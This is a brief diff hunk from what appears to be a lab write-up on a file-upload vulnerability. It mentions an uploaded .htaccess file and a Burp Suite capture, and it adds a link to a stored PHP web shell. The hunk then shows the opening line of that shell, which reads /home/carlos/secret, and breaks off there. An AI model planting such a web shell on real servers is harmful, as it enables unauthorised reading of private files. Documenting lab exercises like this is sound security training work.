@@ -84,7 +84,7 @@ The file avatars/.htaccess has been uploaded.<p><a href="/my-account" title="Ret
 
 ## Recorded file and retrieval response
 
-The next upload captured in Burp Suite contained PHP source.
+The next upload captured in Burp Suite contained PHP source. The recorded page is stored as [php-secret-reader.php](../../scripts/web-shells/php-secret-reader.php).
 
 ```php
 <?php $file=fopen("/home/carlos/secret","r"); 
